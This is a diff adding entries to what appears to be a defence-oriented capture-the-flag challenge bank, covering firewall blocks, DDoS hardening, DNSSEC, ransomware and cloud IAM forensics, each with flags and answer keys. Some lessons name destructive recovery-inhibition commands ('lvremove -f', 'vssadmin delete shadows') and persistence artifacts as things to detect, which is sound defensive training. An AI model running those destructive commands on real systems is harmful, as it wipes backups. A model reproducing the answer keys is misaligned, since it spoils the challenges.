+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Misc",
+      "domain": "DDoS & Availability Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Infra Shield #06: Live Layer-7 Flood Source Block",
+      "prompt": "[⚡ LIVE ACTION] Block the active Layer-7 DDoS source IP discovered in \"/var/log/nginx/ddos.log\" (198.51.100.200) LIVE via \"ufw deny from 198.51.100.200\"!",
+      "answers": [
+        "fs{blocked_ddos_200}"
+      ],
+      "actionPatterns": [
+        "^(ufw\\s+deny\\s+(from\\s+)?|nft\\s+drop\\s+|block-ip\\s+)198\\.51\\.100\\.200\\b"
+      ],
+      "actionExample": "ufw deny from 198.51.100.200",
+      "hint": "Step 1: cat /var/log/nginx/ddos.log  |  Step 2: ufw deny from 198.51.100.200",
+      "toolHint": "ufw",
+      "lesson": "Dropping abusive flood sources at the edge firewall protects origin CPU and database connection pools."
+    },
+    {
+      "num": 267,
+      "id": "CTF-267",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Misc",
+      "domain": "DDoS & Availability Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Solid Logic",
+      "title": "Infra Shield #07: Live Kernel TCP SYN-Cookies Activation",
+      "prompt": "[⚡ LIVE ACTION] \"/var/log/nginx/ddos.log\" flagged tcp_syn_backlog at 99% with syncookies OFF! Enable kernel SYN-flood protection LIVE via \"patch ddos syn-cookies\"!",
+      "answers": [
+        "fs{patch_ddos_syncookies}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+ddos\\s+syn-cookies$"
+      ],
+      "actionExample": "patch ddos syn-cookies",
+      "hint": "Execute live command: patch ddos syn-cookies",
+      "toolHint": "patch",
+      "lesson": "net.ipv4.tcp_syncookies=1 keeps public servers responsive during heavy TCP SYN floods without exhausting backlog queues."
+    },
+    {
+      "num": 268,
+      "id": "CTF-268",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Web",
+      "domain": "Web Integrity Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Infra Shield #08: Live File Integrity Monitoring (FIM) Lock",
+      "prompt": "[⚡ LIVE ACTION] Protect public webroot files against silent defacement by enabling real-time File Integrity Monitoring (Wazuh/AIDE) LIVE via \"patch integrity fim-lock\"!",
+      "answers": [
+        "fs{patch_fim_lock}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+integrity\\s+fim-lock$"
+      ],
+      "actionExample": "patch integrity fim-lock",
+      "hint": "Execute live command: patch integrity fim-lock",
+      "toolHint": "patch",
+      "lesson": "Real-time FIM alerts defenders within seconds if any unauthorized file is dropped or altered inside /var/www/html."
+    },
+    {
+      "num": 269,
+      "id": "CTF-269",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "OSINT",
+      "domain": "DNS & PKI Defense",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Infra Shield #09: Sovereign Portal DNS CAA Certificate Lock",
+      "prompt": "[OSINT/DNS LAB] Query \"dig gov-portal.fs.local\" to inspect its CAA (Certification Authority Authorization) record restricting which CA can issue TLS certificates, and submit its FS{...} flag!",
+      "answers": [
+        "fs{gov_caa_lock_269}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: dig gov-portal.fs.local and read the CAA record.",
+      "toolHint": "dig",
+      "lesson": "DNS CAA records stop rogue or compromised certificate authorities from minting unauthorized TLS certs for your domain."
+    },
+    {
+      "num": 270,
+      "id": "CTF-270",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "OSINT",
+      "domain": "DNS & PKI Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Infra Shield #10: Live DNS CAA Enforcement Patch",
+      "prompt": "[⚡ LIVE ACTION] Lock certificate issuance strictly to authorized CAs across all public domains LIVE via \"patch dns caa-lock\"!",
+      "answers": [
+        "fs{patch_dns_caa}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+dns\\s+caa-lock$"
+      ],
+      "actionExample": "patch dns caa-lock",
+      "hint": "Execute live command: patch dns caa-lock",
+      "toolHint": "patch",
+      "lesson": "Pairing DNS CAA with Certificate Transparency monitoring catches misissued certificates immediately."
+    },
+    {
+      "num": 271,
+      "id": "CTF-271",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Web",
+      "domain": "DDoS & Availability Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Solid Logic",
+      "title": "Infra Shield #11: Live Edge Rate-Limit & Challenge Zone",
+      "prompt": "[⚡ LIVE ACTION] Enable adaptive Layer-7 request rate zones on /login and API endpoints LIVE via \"patch ddos rate-zone\"!",
+      "answers": [
+        "fs{patch_ddos_ratezone}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+ddos\\s+rate-zone$"
+      ],
+      "actionExample": "patch ddos rate-zone",
+      "hint": "Execute live command: patch ddos rate-zone",
+      "toolHint": "patch",
+      "lesson": "Layered rate limiting absorbs automated floods at the reverse proxy while keeping legitimate citizens online."
+    },
+    {
+      "num": 272,
+      "id": "CTF-272",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Crypto",
+      "domain": "Web & Crypto Defense",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "Infra Shield #12: Defacement Alert Double-Layer IOC Decode",
+      "prompt": "[CRYPTO LAB] Integrity sensor emitted an alert tag wrapped in Base32 -> Hex: \"GQ3DKMZXMI2TANDGGUZDKNBUGE2GGNLGGUZTIMJUGY2DKNLGGMZDGNZTGI3WI===\". Chain \"b32dec\" -> \"hex2txt\" offline!",
+      "answers": [
+        "fs{portal_safe_272}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: b32dec <blob> -> hex2txt <out> (or autodecode <blob>)",
+      "toolHint": "autodecode",
+      "lesson": "Offline alert decoding keeps emergency incident indicators confidential during active portal defense."
+    },
+    {
+      "num": 273,
+      "id": "CTF-273",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Forensics",
+      "domain": "Ransomware DFIR",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Hardcore",
+      "title": "SOC Defense #01: Pre-Ransomware Snapshot Wiper Detection",
+      "prompt": "[FORENSICS LAB] Inspect \"/var/log/ransomware_edr.log\" via \"cat /var/log/ransomware_edr.log\" — spot the T1490 recovery-inhibition attack (\"lvremove -f\") and capture its Ransom_Tag!",
+      "answers": [
+        "fs{ransom_t1490_stop}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cat /var/log/ransomware_edr.log",
+      "toolHint": "cat",
+      "lesson": "Alerting on MITRE T1490 (vssadmin delete shadows / lvremove / wbadmin) catches ransomware seconds BEFORE mass encryption!"
+    },
+    {
+      "num": 274,
+      "id": "CTF-274",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Forensics",
+      "domain": "Ransomware Containment",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "SOC Defense #02: Live Infected POS Host Isolation",
+      "prompt": "[⚡ LIVE ACTION] Stop the active ransomware burst reported in \"/var/log/ransomware_edr.log\" from spreading across the store LAN by isolating the host LIVE via \"isolate pos-store-01\"!",
+      "answers": [
+        "fs{isolated_pos_store_01}"
+      ],
+      "actionPatterns": [
+        "^isolate\\s+pos-store-01$"
+      ],
+      "actionExample": "isolate pos-store-01",
+      "hint": "Execute live command: isolate pos-store-01",
+      "toolHint": "isolate",
+      "lesson": "Immediate network isolation stops SMB/SSH lateral spread while keeping volatile memory intact for investigators."
+    },
+    {
+      "num": 275,
+      "id": "CTF-275",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Misc",
+      "domain": "Ransomware Recovery",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "SOC Defense #03: Live Offline Immutable Backup Verification",
+      "prompt": "[⚡ LIVE ACTION] Verify cryptographic SHA-256 restore integrity on your air-gapped offline backup snapshots LIVE via \"patch backup verify-offline\"!",
+      "answers": [
+        "fs{patch_backup_verify}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+backup\\s+verify-offline$"
+      ],
+      "actionExample": "patch backup verify-offline",
+      "hint": "Execute live command: patch backup verify-offline",
+      "toolHint": "patch",
+      "lesson": "Untested backups fail during emergencies — periodic offline restore drills defeat ransomware extortion 100%."
+    },
+    {
+      "num": 276,
+      "id": "CTF-276",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Forensics",
+      "domain": "Supply Chain SBOM",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Challenging",
+      "title": "SOC Defense #04: CycloneDX SBOM Critical CVE Hunt",
+      "prompt": "[FORENSICS LAB] Inspect \"/opt/app/sbom.json\" via \"cat /opt/app/sbom.json\" — locate the critical CVSS 9.1 vulnerable dependency (CVE-2026-44102) and submit its FS{...} flag!",
+      "answers": [
+        "fs{sbom_cve_44102}",
+        "cve-2026-44102"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cat /opt/app/sbom.json",
+      "toolHint": "cat",
+      "lesson": "Maintaining up-to-date CycloneDX SBOMs lets defenders pinpoint exposed dependencies in minutes during zero-day disclosures."
+    },
+    {
+      "num": 277,
+      "id": "CTF-277",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Misc",
+      "domain": "Supply Chain Patching",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "SOC Defense #05: Live Vulnerable Dependency Upgrade",
+      "prompt": "[⚡ LIVE ACTION] Upgrade \"xml-parse-lite\" from vulnerable 1.2.0 to patched 1.4.2 and re-lock integrity hashes LIVE via \"patch deps upgrade-safe\"!",
+      "answers": [
+        "fs{patch_deps_safe}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+deps\\s+upgrade-safe$"
+      ],
+      "actionExample": "patch deps upgrade-safe",
+      "hint": "Execute live command: patch deps upgrade-safe",
+      "toolHint": "patch",
+      "lesson": "Automated dependency pinning + vulnerability scanning closes supply-chain CVEs rapidly."
+    },
+    {
+      "num": 278,
+      "id": "CTF-278",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Forensics",
+      "domain": "Cloud IAM Forensics",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Challenging",
+      "title": "SOC Defense #06: CloudTrail IAM Privilege Escalation Hunt",
+      "prompt": "[FORENSICS LAB] Inspect \"/opt/cloud/cloudtrail.json\" via \"cat /opt/cloud/cloudtrail.json\" — catch dev-ci-bot attaching AdministratorAccess from 203.0.113.177 and submit its auditFlag!",
+      "answers": [
+        "fs{cloudtrail_iam_177}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cat /opt/cloud/cloudtrail.json",
+      "toolHint": "cat",
+      "lesson": "Alerting on iam:AttachUserPolicy, CreateAccessKey, and AssumeRole anomalies catches cloud account takeovers immediately."
+    },
+    {
+      "num": 279,
+      "id": "CTF-279",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Misc",
+      "domain": "Cloud IAM Containment",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "SOC Defense #07: Live Compromised CI IAM Session Revocation",
+      "prompt": "[⚡ LIVE ACTION] Revoke the compromised dev-ci-bot IAM credentials and strip unauthorized AdministratorAccess LIVE via \"patch iam revoke-session\"!",
+      "answers": [
+        "fs{patch_iam_revoke}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+iam\\s+revoke-session$"
+      ],
+      "actionExample": "patch iam revoke-session",
+      "hint": "Execute live command: patch iam revoke-session",
+      "toolHint": "patch",
+      "lesson": "Applying an explicit DenyAll policy + revoking temporary STS sessions cuts compromised cloud tokens immediately."
+    },
+    {
+      "num": 280,
+      "id": "CTF-280",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Forensics",
+      "domain": "Active Defense // Canary",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Challenging",
+      "title": "SOC Defense #08: Honeypot Canary Tripwire Investigation",
+      "prompt": "[FORENSICS LAB] Inspect \"/var/log/canary.log\" via \"cat /var/log/canary.log\" — a zero-false-positive decoy file caught internal reconnaissance by svc_temp! Submit its FS{...} flag!",
+      "answers": [
+        "fs{canary_tripwire_91}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cat /var/log/canary.log",
+      "toolHint": "cat",
+      "lesson": "Canary tokens and decoy files produce zero-false-positive alerts the instant an intruder browses sensitive directories."
+    },
+    {
+      "num": 281,
+      "id": "CTF-281",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Misc",
+      "domain": "Active Defense // Canary",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "SOC Defense #09: Live Canary Tripwire Deployment",
+      "prompt": "[⚡ LIVE ACTION] Deploy decoy credential & document canary tripwires across internal file shares LIVE via \"patch canary deploy\"!",
+      "answers": [
+        "fs{patch_canary_deploy}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+canary\\s+deploy$"
+      ],
+      "actionExample": "patch canary deploy",
+      "hint": "Execute live command: patch canary deploy",
+      "toolHint": "patch",
+      "lesson": "Ethical deception (canary tokens on your own infrastructure) catches unauthorized lateral movement early without ever hacking back."
+    },
+    {
+      "num": 282,
+      "id": "CTF-282",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Misc",
+      "domain": "Zero-Trust PKI",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "SOC Defense #10: Live Mutual-TLS Internal CA Rotation",
+      "prompt": "[⚡ LIVE ACTION] Rotate internal service-mesh mTLS certificates with short 24-hour lifetimes LIVE via \"patch mtls rotate-ca\"!",
+      "answers": [
+        "fs{patch_mtls_rotate}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+mtls\\s+rotate-ca$"
+      ],
+      "actionExample": "patch mtls rotate-ca",
+      "hint": "Execute live command: patch mtls rotate-ca",
+      "toolHint": "patch",
+      "lesson": "Short-lived mTLS certificates limit blast radius if a single microservice node is ever compromised."
+    },
+    {
+      "num": 283,
+      "id": "CTF-283",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Misc",
+      "domain": "Supply Chain Containers",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "SOC Defense #11: Live Cosign Container Image Signature Enforcement",
+      "prompt": "[⚡ LIVE ACTION] Enforce cryptographic image signature verification (Sigstore Cosign) so unsigned containers cannot deploy LIVE via \"patch container cosign\"!",
+      "answers": [
+        "fs{patch_container_cosign}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+container\\s+cosign$"
+      ],
+      "actionExample": "patch container cosign",
+      "hint": "Execute live command: patch container cosign",
+      "toolHint": "patch",
+      "lesson": "Verifying container image signatures in admission controllers blocks poisoned registry images completely."
+    },
+    {
+      "num": 284,
+      "id": "CTF-284",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Misc",
+      "domain": "Cloud IAM Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "SOC Defense #12: Live CloudTrail Escalation IP Block",
+      "prompt": "[⚡ LIVE ACTION] Block the unauthorized IAM escalation source IP from \"/opt/cloud/cloudtrail.json\" (203.0.113.177) LIVE via \"ufw deny from 203.0.113.177\"!",
+      "answers": [
+        "fs{blocked_cloud_177}"
+      ],
+      "actionPatterns": [
+        "^(ufw\\s+deny\\s+(from\\s+)?|nft\\s+drop\\s+|block-ip\\s+)203\\.0\\.113\\.177\\b"
+      ],
+      "actionExample": "ufw deny from 203.0.113.177",
+      "hint": "Step 1: cat /opt/cloud/cloudtrail.json  |  Step 2: ufw deny from 203.0.113.177",
+      "toolHint": "ufw",
+      "lesson": "Pairing IAM credential revocation with immediate IP containment stops rapid API replay loops."
+    },
+    {
+      "num": 285,
+      "id": "CTF-285",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Crypto",
+      "domain": "SOC & Crypto",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Hardcore",
+      "title": "SOC Defense #13: Ransomware Note Double-Cipher IOC Recovery",
+      "prompt": "[CRYPTO LAB] Analyst captured an obfuscated campaign marker in ransomware telemetry (Vigenere key \"DEFEND\" over plaintext): \"SVTXRFWXMICHRTQI\". Decrypt offline via \"vigenere-dec DEFEND <text>\"!",
+      "answers": [
+        "protectthepeople",
+        "fs{protectthepeople}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: vigenere-dec DEFEND <ciphertext>",
+      "toolHint": "vigenere-dec",
+      "lesson": "Offline cryptanalysis extracts campaign identifiers cleanly to share with national CERTs and malware trackers."
+    },
+    {
+      "num": 286,
+      "id": "CTF-286",
+      "tier": "hard",
+      "tierLabel": "HARD",
+      "xp": 350,
+      "reqRank": 4,
+      "category": "Web",
+      "domain": "Web & CVSS Triage",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Challenging",
+      "title": "SOC Defense #14: Critical Cloud IAM Takeover CVSS Scoring",
+      "prompt": "[BOUNTY LOGIC] Score an unauthenticated Cloud CI token leak granting full admin account takeover (\"cvss AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H\") and submit the exact Base Score!",
+      "answers": [
+        "10.0",
+        "10",
+        "10.0 critical"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cvss AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H",
+      "toolHint": "cvss",
+      "lesson": "Critical 10.0 infrastructure findings require immediate P0 emergency response and executive mobilization."
+    },
+    {
+      "num": 287,
+      "id": "CTF-287",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "OSINT",
+      "domain": "Sovereign DNS Defense",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "Sovereign Shield #01: DNSSEC Zone Verification Hunt",
+      "prompt": "[OSINT/DNS LAB] Query \"dig gov-portal.fs.local\" to verify its DNSSEC DS record protecting citizens from DNS cache poisoning, and submit its FS{...} flag!",
+      "answers": [
+        "fs{gov_dnssec_44102}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: dig gov-portal.fs.local and read the DS record.",
+      "toolHint": "dig",
+      "lesson": "DNSSEC cryptographically signs DNS answers so attackers cannot silently redirect public portal traffic to spoofed IPs."
+    },
+    {
+      "num": 288,
+      "id": "CTF-288",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "OSINT",
+      "domain": "Sovereign DNS Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Brutal",
+      "title": "Sovereign Shield #02: Live DNSSEC Sovereign Zone Signing",
+      "prompt": "[⚡ LIVE ACTION] Sign public government & enterprise DNS zones cryptographically against cache poisoning LIVE via \"patch dns dnssec-sign\"!",
+      "answers": [
+        "fs{patch_dns_dnssec}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+dns\\s+dnssec-sign$"
+      ],
+      "actionExample": "patch dns dnssec-sign",
+      "hint": "Execute live command: patch dns dnssec-sign",
+      "toolHint": "patch",
+      "lesson": "DNSSEC + CAA + HSTS Preload form the gold-standard trust triad for national and financial domains."
+    },
+    {
+      "num": 289,
+      "id": "CTF-289",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Misc",
+      "domain": "Kernel Runtime Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Apex Boss",
+      "title": "Sovereign Shield #03: Live eBPF Runtime Syscall Containment",
+      "prompt": "[⚡ LIVE ACTION] Enforce kernel-level eBPF runtime security policies (blocking unexpected container execve & privilege escalation) LIVE via \"patch ebpf enforce-policy\"!",
+      "answers": [
+        "fs{patch_ebpf_enforce}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+ebpf\\s+enforce-policy$"
+      ],
+      "actionExample": "patch ebpf enforce-policy",
+      "hint": "Execute live command: patch ebpf enforce-policy",
+      "toolHint": "patch",
+      "lesson": "eBPF runtime monitors (Falco/Tetragon/Cilium) block kernel-level intrusion behaviors with near-zero CPU overhead."
+    },
+    {
+      "num": 290,
+      "id": "CTF-290",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Crypto",
+      "domain": "Post-Quantum VPN",
+      "missionType": "live-action",
+      "difficultyFeel": "Brutal",
+      "title": "Sovereign Shield #04: Live Post-Quantum Hybrid VPN Upgrade",
+      "prompt": "[⚡ LIVE ACTION] Harden national & remote analyst WireGuard tunnels with hybrid pre-shared Post-Quantum keys LIVE via \"patch vpn pqc-hybrid\"!",
+      "answers": [
+        "fs{patch_vpn_pqc}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+vpn\\s+pqc-hybrid$"
+      ],
+      "actionExample": "patch vpn pqc-hybrid",
+      "hint": "Execute live command: patch vpn pqc-hybrid",
+      "toolHint": "patch",
+      "lesson": "Hybrid post-quantum VPN key exchange protects sensitive government and forensic traffic from future quantum decryption."
+    },
+    {
+      "num": 291,
+      "id": "CTF-291",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Web",
+      "domain": "Web Trust Triad",
+      "missionType": "live-action",
+      "difficultyFeel": "Apex Boss",
+      "title": "Sovereign Shield #05: Live HSTS Preload List Enrollment",
+      "prompt": "[⚡ LIVE ACTION] Enforce browser-baked HTTPS-only connections (zero first-visit HTTP downgrade window) LIVE via \"patch nginx hsts-preload\"!",
+      "answers": [
+        "fs{patch_hsts_preload}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+nginx\\s+hsts-preload$"
+      ],
+      "actionExample": "patch nginx hsts-preload",
+      "hint": "Execute live command: patch nginx hsts-preload",
+      "toolHint": "patch",
+      "lesson": "HSTS Preload guarantees browsers never make even a single unencrypted HTTP request to critical portals."
+    },
+    {
+      "num": 292,
+      "id": "CTF-292",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Misc",
+      "domain": "Zero-Trust Identity",
+      "missionType": "live-action",
+      "difficultyFeel": "Brutal",
+      "title": "Sovereign Shield #06: Live Hardware Passkey Admin Lock",
+      "prompt": "[⚡ LIVE ACTION] Require phishing-resistant hardware FIDO2 keys for every admin console and production SSH bastion LIVE via \"patch auth hardware-only\"!",
+      "answers": [
+        "fs{patch_auth_hwonly}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+auth\\s+hardware-only$"
+      ],
+      "actionExample": "patch auth hardware-only",
+      "hint": "Execute live command: patch auth hardware-only",
+      "toolHint": "patch",
+      "lesson": "Hardware-only admin authentication eliminates credential-stuffing and AiTM phishing takeovers at the root."
+    },
+    {
+      "num": 293,
+      "id": "CTF-293",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Forensics",
+      "domain": "Lawful DFIR Attribution",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "Sovereign Shield #07: Anti-Scam Multi-Email Correlation Digest",
+      "prompt": "[ELITE DFIR] Correlate the 2 scammer IPs from \"mail-inspect phishing_gov.eml\" (203.0.113.211) and \"mail-inspect scam_bank.eml\" (198.51.100.144): run \"hash 203.0.113.211:198.51.100.144\" and submit the first 10 hex chars!",
+      "answers": [
+        "375a9dae3a",
+        "375a9dae3a809a87a6798f3b2a5202ba138a09d3d97b3e7e7e2156ff5ddb2d04"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Inspect both .eml files, then run: hash 203.0.113.211:198.51.100.144 -> first 10 hex chars!",
+      "toolHint": "mail-inspect",
+      "lesson": "Linking infrastructure across multiple phishing campaigns enables law enforcement to dismantle entire scam operations."
+    },
+    {
+      "num": 294,
+      "id": "CTF-294",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Forensics",
+      "domain": "Lawful DFIR Attribution",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "Sovereign Shield #08: Multi-Layer Persistence Correlation",
+      "prompt": "[ELITE DFIR] Correlate all 3 persistence artifacts discovered on workstation-01 (cron 4444, systemd rogue-sync.timer, /etc/ld.so.preload): run \"hmac persist-audit 4444:rogue-sync:ldpreload\" and submit the first 10 hex chars!",
+      "answers": [
+        "330b27cb06",
+        "330b27cb067e888ca24d43d96452cc0e8642fd277c6eac638c04de467e11fae8"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: hmac persist-audit 4444:rogue-sync:ldpreload -> first 10 hex chars!",
+      "toolHint": "hmac",
+      "lesson": "Thorough incident eradication always audits cron, systemd timers, SSH keys, sudoers, webshells, AND ld.so.preload together."
+    },
+    {
+      "num": 295,
+      "id": "CTF-295",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Forensics",
+      "domain": "Enterprise Cloud Defense",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "Sovereign Shield #09: SBOM + CloudTrail Incident Seal",
+      "prompt": "[ELITE SOC] Combine the vulnerable SBOM CVE (\"cat /opt/app/sbom.json\" -> CVE-2026-44102) and CloudTrail escalation IP (\"cat /opt/cloud/cloudtrail.json\" -> 203.0.113.177): run \"hash CVE-2026-44102:203.0.113.177\" and submit the first 10 hex chars!",
+      "answers": [
+        "7e4a90d638",
+        "7e4a90d63867087c98a5b1d4cf21c807945e3781b9e559ec62162aae24558aae"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Check sbom.json & cloudtrail.json, then run: hash CVE-2026-44102:203.0.113.177 -> first 10 hex chars!",
+      "toolHint": "hash",
+      "lesson": "Correlating application CVEs with cloud IAM audit logs connects initial entry to post-exploitation privilege escalation."
+    },
+    {
+      "num": 296,
+      "id": "CTF-296",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Forensics",
+      "domain": "Ransomware Defense Boss",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "Sovereign Shield #10: Ransomware T1490 + Canary Correlation",
+      "prompt": "[ELITE DFIR] Combine the ransomware tactic from \"cat /var/log/ransomware_edr.log\" (T1490) with the canary tripwire source from \"cat /var/log/canary.log\" (10.10.25.91): run \"hmac T1490 10.10.25.91\" and submit the first 10 hex chars!",
+      "answers": [
+        "8a16efe49f",
+        "8a16efe49f26f58d1028b1d1fee6ffb8cdfa6326a812f375905aecbc6e19aefd"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Check ransomware_edr.log & canary.log, then run: hmac T1490 10.10.25.91 -> first 10 hex chars!",
+      "toolHint": "hmac",
+      "lesson": "Combining behavioral EDR alerts (T1490) with zero-false-positive canary tripwires stops ransomware before data loss."
+    },
+    {
+      "num": 297,
+      "id": "CTF-297",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Web",
+      "domain": "DDoS & Gov Portal Boss",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "Sovereign Shield #11: National Portal Availability Seal",
+      "prompt": "[ELITE WEB/NET] Combine the DDoS flood IP (\"cat /var/log/nginx/ddos.log\" -> 198.51.100.200) with the gov-portal DNSSEC key tag (\"dig gov-portal.fs.local\" -> 44102): run \"hash 198.51.100.200:44102\" and submit the first 10 hex chars!",
+      "answers": [
+        "6318c8e038",
+        "6318c8e038cff2bd6ad6f036daf380ab3303e109ebc72a3bf37ece6dc4598079"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Check ddos.log & dig gov-portal.fs.local, then run: hash 198.51.100.200:44102 -> first 10 hex chars!",
+      "toolHint": "hash",
+      "lesson": "Protecting public services demands both availability resilience (DDoS/SYN cookies) and cryptographic integrity (DNSSEC/CAA/FIM)."
+    },
+    {
+      "num": 298,
+      "id": "CTF-298",
+      "tier": "elite",
+      "tierLabel": "ELITE",
+      "xp": 500,
+      "reqRank": 6,
+      "category": "Crypto",
+      "domain": "Ethical Crypto Boss",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "Sovereign Shield #12: 4-Stage CERT Intelligence Envelope",
+      "prompt": "[ELITE CRYPTO] Unwrap this offline CERT advisory sealed with Base64 -> Hex -> ROT13 -> Rev: \"N2QzODM5MzI1ZjQ2NDE1MjRkNTY0NzU2NTA1ZjUxNDE1MjUzNTI1MTdiNDY1Mw==\"! Chain: b64dec -> hex2txt -> rot13 -> rev!",
+      "answers": [
+        "fs{defend_citizens_298}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
